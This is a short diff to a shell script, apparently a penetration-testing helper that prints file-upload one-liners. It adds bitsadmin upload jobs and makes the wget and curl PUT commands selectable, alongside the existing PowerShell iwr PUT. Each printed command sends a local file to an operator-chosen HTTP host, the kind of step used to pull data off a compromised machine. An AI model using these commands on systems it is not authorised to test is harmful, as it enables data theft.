@@ -135,7 +135,14 @@ upload_file() {
         echo "File must be specified for upload."
         return 1
     fi
-    echo "iwr -Uri http://$http_ip:$http_port/$file -InFile \"$infile\" -Method Put -UseBasicParsing ;"
+    if [[ $windows_download_type == "bitsadmin" ]]; then
+        echo "bitsadmin /create /upload MyWebDAVUpload;"
+        echo "bitsadmin /addfile MyWebDAVUpload http://$http_ip:$http_port/$file $infile;"
+        echo "bitsadmin /resume MyWebDAVUpload;"
+        echo "bitsadmin /complete MyWebDAVUpload;"
+    else
+        echo "iwr -Uri http://$http_ip:$http_port/$file -InFile \"$infile\" -Method Put -UseBasicParsing ;"
+    fi
 }
 
 upload_file_windows() {
@@ -155,9 +162,16 @@ upload_file_linux() {
     if [ -z "$http_ip" ] || [ -z "$http_port" ]; then
         echo "HTTP IP or port is not set."
         return 1
-    fi    
-    echo "wget --method=PUT --body-file=$infile http://$http_ip:$http_port/$file"
-    echo "curl -X PUT --upload-file $infile http://$http_ip:$http_port/$file"
+    fi
+    if [[ -z "$upload_method" ]]; then
+        upload_method="wget,curl"
+    fi   
+    if [[ "$upload_method" == *"wget"* ]]; then
+        echo "wget --method=PUT --body-file=$infile http://$http_ip:$http_port/$file"
+    fi
+    if [[ "$upload_method" == *"curl"* ]]; then
+        echo "curl -X PUT --upload-file $infile http://$http_ip:$http_port/$file"
+    fi
 }
 
 upload_file_python() {
